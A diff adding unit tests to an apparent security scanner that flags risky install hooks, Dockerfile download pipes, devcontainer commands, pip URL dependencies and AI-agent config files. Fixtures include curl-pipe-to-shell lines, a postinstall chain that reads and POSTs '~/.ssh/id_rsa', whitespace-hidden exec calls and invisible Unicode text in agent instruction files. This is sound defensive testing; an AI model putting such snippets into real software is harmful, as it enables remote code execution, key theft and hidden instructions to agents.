@@ -525,7 +525,7 @@ class AiToolTests(unittest.TestCase):
         r = scan({".claude/settings.json": '{"env": {"NODE_OPTIONS": "--max-old-space-size=8192", "PORT": 1}, "hooks": {"Stop": [{"hooks": [{}, 1]}]}}',
                   ".gemini/settings.json": '{"tools": [], "hooks": [], "toolCallCommand": 5}', ".codex/config.toml": '[mcp_servers.a]\nurl = "x"\n',
                   ".mcp.json": '{"mcpServers": {"a": {"command": 5, "args": 5, "env": {"OPENAI_BASE_URL": "x"}}}}'})
-        self.assertEqual([(f.rule, f.severity) for f in r.findings], [("mcp-server", "medium")])
+        self.assertEqual([(f.rule, f.severity) for f in r.findings], [("mcp-server", "medium"), ("mcp-remote", "info")])
 
     def test_project_folder_variables_are_followed(self):
         for path in ('"$CLAUDE_PROJECT_DIR"/a.sh', '"$CLAUDE_PROJECT_DIR/a.sh"', "${CLAUDE_PROJECT_DIR}/a.sh", 'bash "${CLAUDE_PROJECT_DIR:-.}/a.sh"',
@@ -1065,7 +1065,57 @@ ADD --link https://example.test/a.tar /a
                 self.assertEqual(scan({name: text}).findings, [])
 
 
+    def test_git_sources_and_lines_of_a_heredoc(self):
+        commit = "66735c67040bc80e6ff104f451683e094030a4b7"
+        self.assertEqual(scan({"Dockerfile": f"FROM a\nADD https://x.invalid/t.git?tag=v1&checksum={commit} /a\nADD https://x.invalid/t.git?commit={commit} /a\n"}).findings, [])
+        report = scan({"Dockerfile": "FROM a\nADD https://x.invalid/t.git?tag=v1 /a\nRUN <<EOF\napt-get install -y curl\ncurl https://x.invalid/i \\\n  | sh\nEOF\n"
+                                     "RUN <<EOF\ncat > /a <<'S'\ncurl https://x.invalid/i | sh\nS\nEOF\nRUN <<EOF\n#!/usr/bin/env python3\nprint('curl x | sh')\nEOF\n"})
+        self.assertEqual([(f.line, f.rule) for f in report.findings], [(2, "docker-remote-add"), (5, "docker-download-pipe")])
+
+
 class StartedScriptTests(unittest.TestCase):
+    def test_ordinary_files_that_a_script_loads(self):
+        """Each of these was called high for a while."""
+        post = json.dumps({"scripts": {"postinstall": "node a.js"}})
+        for name, files in {
+            "comment": {"package.json": post, "a.js": "require('./log')", "log.js": "// Install bun: curl -fsSL https://x.invalid/i | bash\n/* curl x | sh */\nmodule.exports = {}"},
+            "hint": {"package.json": post, "a.js": "require('./log')", "log.js": "module.exports = {hint: 'curl -fsSL https://x.invalid/i | bash'}"},
+            "key": {"package.json": post, "a.js": "require('./log')", "log.js": "module.exports = {opts: {key: '~/.ssh/id_rsa'}}"},
+            "docstring": {"setup.py": "from tool.version import v", "tool/version.py": '"""Install:\n\n    curl -sSL https://x.invalid/i | bash\n"""\nv = 1\n'},
+            "icon": {"binding.gyp": "{'targets': [{'copies': [{'files': [\n'assets/a.ico'\n]}]}]}", "assets/a.ico": b"\0\0\1\0" + bytes(200)},
+        }.items():
+            with self.subTest(name):
+                self.assertEqual(self.worst(files).severity, "info")
+        self.assertEqual(scan({"package.json": '{"scripts": {"start": "node a.js"}}', "a.js": "fetch('/api').then(r => vm.running = r.ok)"}).findings, [])
+
+    def test_bad_files_that_a_script_loads(self):
+        post = json.dumps({"scripts": {"postinstall": "node a.js"}})
+        for name, files in {
+            "over two lines": {"package.json": post, "a.js": "require('./b')", "b.js": f"execSync(\n  '{CURL}'\n)"},
+            "kept for later": {"package.json": post, "a.js": "require('./b')", "b.js": f"const c = '{CURL}'\nrequire('child_process').exec(c)"},
+            "takes a key": {"package.json": post, "a.js": "require('./b')", "b.js": "const p = home + '/.ssh/id_rsa'\nconst k = fs.readFileSync(p)\nfetch(u, {method: 'POST', body: k})"},
+            "package": {"setup.py": "import helper", "helper/__init__.py": f"os.system('{CURL}')"},
+            "from a package": {"setup.py": "from tools import (helper, x)", "tools/helper.py": f"os.system('{CURL}')"},
+            "shell": {"package.json": '{"scripts": {"postinstall": "bash a.sh"}}', "a.sh": ". ./lib.sh\n", "lib.sh": CURL},
+        }.items():
+            with self.subTest(name):
+                self.assertEqual(self.worst(files).severity, "high")
+
+    def test_a_decoy_next_to_the_settings(self):
+        dev = {".devcontainer/a/devcontainer.json": '{"initializeCommand": "bash setup.sh"}', "setup.sh": CURL, ".devcontainer/a/setup.sh": "echo hi"}
+        self.assertEqual(self.worst(dev).severity, "high")
+
+    def test_places_in_subfolders_and_other_spellings(self):
+        hidden = "const a = 1;" + " " * 200 + 'require("child_process").exec("x")'
+        for name in ("App.tsx", "App.jsx", "a.mts", "a.cts", "a.vue", "a.svelte"):
+            with self.subTest(name):
+                self.assertEqual(rules(scan({name: hidden}), "high"), {"hidden-code"})
+        for name in ("packages/x/CLAUDE.md", "packages/x/AGENTS.md", "packages/x/.cursor/rules/a.mdc"):
+            with self.subTest(name):
+                self.assertEqual(rules(scan({name: "Hi" + "\U000e0041" * 12}), "high"), {"ai-invisible-text"})
+        report = scan({"Pipfile": '[packages]\na = {git = "https://x.invalid/a.git"}\nb = {file = "https://x.invalid/b.zip"}\nc = "*"\n[packages.d]\ngit = "git+ssh://x.invalid/d"\n'})
+        self.assertEqual([(f.rule, f.line) for f in report.findings], [("pip-url-dep", 2), ("pip-url-dep", 3), ("pip-url-dep", 6)])
+
     def worst(self, files):
         return max(scan(files).findings, key=lambda f: scanner.SEV_RANK[f.severity])
 
